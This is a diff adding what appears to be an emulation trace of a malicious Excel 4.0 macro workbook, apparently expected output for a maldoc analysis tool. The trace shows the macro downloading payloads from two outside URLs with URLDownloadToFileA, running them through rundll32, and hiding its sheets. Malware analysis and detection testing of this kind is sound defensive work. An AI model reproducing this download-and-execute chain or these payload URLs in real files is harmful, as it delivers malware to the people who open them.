@@ -1,0 +1,27 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc4!BA5
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc4!BA5
+XLM:BA8                                          , FullEvaluation    , BA17()
+XLM:BA18                                         , FullEvaluation    , FORMULA("https://hallakjewelry.com/wRVyQrkX/utka.html",Doc3!AY13)
+XLM:BA19                                         , FullEvaluation    , FORMULA("URLDownloadToFileA",Doc3!AY11)
+XLM:BA21                                         , FullEvaluation    , FORMULA("https://founderscirclecapital.eu/BMqXKrcdkQ4/utka.html",Doc3!AY14)
+XLM:BA23                                         , FullEvaluation    , FORMULA("JJCCBB",Doc3!AY12)
+XLM:BA24                                         , FullEvaluation    , BA11()
+XLM:BA13                                         , FullEvaluation    , FORMULA("EXEC(""rundll32 ..\durio.fur,DllRegisterServer"")",Doc3!AW14)
+XLM:BA14                                         , FullEvaluation    , FORMULA("EXEC(""rundll32 ..\durio.fur1,DllRegisterServer"")",Doc3!AW15)
+XLM:BA16                                         , FullEvaluation    , BA25()
+XLM:BA26                                         , PartialEvaluation , WORKBOOK.HIDE("Doc2",1)
+XLM:BA27                                         , PartialEvaluation , WORKBOOK.HIDE("Doc3",1)
+XLM:BA28                                         , PartialEvaluation , WORKBOOK.HIDE("Doc4",1)
+XLM:BA29                                         , FullEvaluation    , FORMULA("URLMon",Doc3!AY10)
+XLM:BA29                                         , FullEvaluation    , FORMULA("CALL(""URLMon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://hallakjewelry.com/wRVyQrkX/utka.html"",""..\durio.fur"",0,0)",Doc3!AW10)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://hallakjewelry.com/wRVyQrkX/utka.html","..\durio.fur",0,0) -> 0 [PartialEvaluation]
+XLM:BA29                                         , FullEvaluation    , FORMULA("CALL(""URLMon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://founderscirclecapital.eu/BMqXKrcdkQ4/utka.html"",""..\durio.fur1"",0,0)",Doc3!AW11)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://founderscirclecapital.eu/BMqXKrcdkQ4/utka.html","..\durio.fur1",0,0) -> 0 [PartialEvaluation]
+XLM:BA29                                         , FullEvaluation    , RUN(Doc3!AW7)
+XLM:BA29                                         , FullEvaluation    , false
+XLM:AW10                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"https://hallakjewelry.com/wRVyQrkX/utka.html","..\durio.fur",0,0)
+XLM:AW11                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"https://founderscirclecapital.eu/BMqXKrcdkQ4/utka.html","..\durio.fur1",0,0)
+XLM:AW14                                         , HostAction        , EXEC("rundll32 ..\durio.fur,DllRegisterServer")
+XLM:AW15                                         , HostAction        , EXEC("rundll32 ..\durio.fur1,DllRegisterServer")
+XLM:AW19                                         , End               , HALT()
